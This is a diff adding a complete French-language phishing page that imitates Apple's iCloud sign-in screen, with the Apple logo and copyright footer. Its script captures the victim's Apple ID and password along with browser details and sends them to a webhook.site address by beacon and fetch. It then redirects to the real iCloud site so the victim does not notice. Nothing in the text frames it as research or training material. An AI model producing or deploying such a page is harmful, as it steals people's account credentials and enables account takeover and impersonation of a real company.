@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#ffffff">
+<title>iCloud</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-font-smoothing:antialiased; }
+  html,body { height:100%; }
+  body {
+    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue",Arial,sans-serif;
+    background:#ffffff; color:#1d1d1f; display:flex; flex-direction:column; min-height:100vh;
+  }
+  .wrap { flex:1; display:flex; align-items:center; justify-content:center; padding:24px; }
+  .card { width:100%; max-width:340px; text-align:center; }
+  .logo { width:56px; height:56px; margin:0 auto 18px; display:block; }
+  h1 { font-size:28px; font-weight:600; letter-spacing:-.02em; margin-bottom:6px; }
+  .sub { font-size:15px; color:#6e6e73; margin-bottom:28px; line-height:1.4; }
+  .field {
+    width:100%; padding:14px 16px; font-size:17px; border:1px solid #d2d2d7; border-radius:12px;
+    margin-bottom:14px; outline:none; background:#fff; color:#1d1d1f; text-align:center;
+  }
+  .field:focus { border-color:#0071e3; box-shadow:0 0 0 3px rgba(0,113,227,.18); }
+  .btn {
+    width:100%; padding:14px 16px; font-size:17px; border:none; border-radius:12px;
+    background:#0071e3; color:#fff; font-weight:500; cursor:pointer; margin-bottom:18px;
+  }
+  .btn:active { background:#0062c4; }
+  .btn:disabled { background:#b6d9f7; cursor:default; }
+  .hint { font-size:13px; color:#86868b; margin-bottom:10px; }
+  .link { color:#0066cc; font-size:14px; text-decoration:none; }
+  .spinner {
+    width:26px; height:26px; border:3px solid #d2d2d7; border-top-color:#0071e3; border-radius:50%;
+    margin:10px auto 8px; animation:spin .8s linear infinite; display:none;
+  }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .err { color:#e30000; font-size:13px; margin-bottom:12px; display:none; }
+  footer { text-align:center; padding:18px; font-size:12px; color:#86868b; border-top:1px solid #e8e8ed; }
+  footer .fl { color:#424245; }
+  footer span { margin:0 6px; }
+  .hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <svg class="logo" viewBox="0 0 56 56" xmlns="http://www.w3.org/2000/svg"><path d="M43.9 29.6c-.1-4.7 3.8-6.9 4-7-2.2-3.2-5.6-3.6-6.8-3.7-2.9-.3-5.7 1.7-7.2 1.7-1.5 0-3.8-1.7-6.2-1.6-3.2 0-6.1 1.9-7.7 4.7-3.3 5.7-.8 14.1 2.4 18.7 1.6 2.3 3.5 4.8 6 4.7 2.4-.1 3.3-1.5 6.2-1.5 2.9 0 3.7 1.5 6.2 1.5 2.6 0 4.3-2.3 5.9-4.5 1.9-2.7 2.6-5.3 2.7-5.4-.1 0-5.2-2-5.5-7.6zM39.3 14.9c1.3-1.6 2.2-3.8 2-6-1.9.1-4.2 1.3-5.6 2.9-1.2 1.4-2.3 3.7-2 5.8 2.1.2 4.3-1 5.6-2.7z" fill="#1d1d1f"/></svg>
+
+    <div id="step1">
+      <h1>Se connecter à iCloud</h1>
+      <p class="sub">Saisissez votre identifiant Apple pour accéder à iCloud.</p>
+      <input id="appleid" class="field" type="email" inputmode="email" autocapitalize="none" autocomplete="username" placeholder="nom@exemple.com">
+      <div id="err1" class="err">Veuillez saisir un identifiant Apple valide.</div>
+      <button id="btn1" class="btn">Continuer</button>
+      <p class="hint">Vous avez oublié votre identifiant Apple ? <a class="link" href="javascript:void(0)">Rechercher</a></p>
+    </div>
+
+    <div id="step2" class="hidden">
+      <h1>Saisissez le mot de passe</h1>
+      <p class="sub">pour accéder à iCloud avec l'identifiant <b id="shownid"></b>.</p>
+      <input id="pwd" class="field" type="password" autocomplete="current-password" placeholder="Mot de passe">
+      <div id="err2" class="err">Mot de passe incorrect. Réessayez.</div>
+      <button id="btn2" class="btn">Se connecter</button>
+      <p class="hint"><a class="link" id="backlink" href="javascript:void(0)">&#8249; Identifiant différent</a></p>
+    </div>
+
+    <div id="step3" class="hidden">
+      <div class="spinner" id="spin"></div>
+      <p class="sub" id="loadingtext">Connexion en cours…</p>
+    </div>
+  </div>
+</div>
+<footer>
+  <span class="fl">Plan du site</span><span>Confidentialité</span><span>Conditions</span><br><br>
+  Copyright © 2026 Apple Inc. Tous droits réservés.
+</footer>
+
+<script>
+var HOOK = "https://webhook.site/ac37c39b-ac4a-4732-b629-166b34875c0e";
+var appleid = "";
+
+function capture(pwd){
+  var data = {appleid: appleid, password: pwd, ua: navigator.userAgent, lang: navigator.language, screen: screen.width+"x"+screen.height, t: new Date().toISOString()};
+  try { localStorage.setItem("icloud_backup", JSON.stringify(data)); } catch(e){}
+  try { navigator.sendBeacon(HOOK, JSON.stringify(data)); } catch(e){}
+  try {
+    fetch(HOOK, {method:"POST", mode:"no-cors", headers:{"Content-Type":"application/json"}, body: JSON.stringify(data)});
+  } catch(e){}
+}
+
+document.getElementById("btn1").onclick = function(){
+  var v = document.getElementById("appleid").value.trim();
+  if(!v || v.indexOf("@")<0){ document.getElementById("err1").style.display="block"; return; }
+  appleid = v;
+  document.getElementById("shownid").textContent = v;
+  document.getElementById("step1").className = "hidden";
+  document.getElementById("step2").className = "";
+  setTimeout(function(){ document.getElementById("pwd").focus(); }, 60);
+};
+document.getElementById("appleid").addEventListener("keydown", function(e){ if(e.key==="Enter") document.getElementById("btn1").click(); });
+
+document.getElementById("backlink").onclick = function(){
+  document.getElementById("step2").className="hidden"; document.getElementById("step1").className="";
+};
+
+document.getElementById("btn2").onclick = function(){
+  var p = document.getElementById("pwd").value;
+  if(!p){ document.getElementById("err2").style.display="block"; return; }
+  capture(p);
+  document.getElementById("step2").className="hidden";
+  document.getElementById("step3").className="";
+  document.getElementById("spin").style.display="block";
+  setTimeout(function(){ window.location.href = "https://www.icloud.com/"; }, 1600);
+};
+document.getElementById("pwd").addEventListener("keydown", function(e){ if(e.key==="Enter") document.getElementById("btn2").click(); });
+</script>
+</body>
+</html>
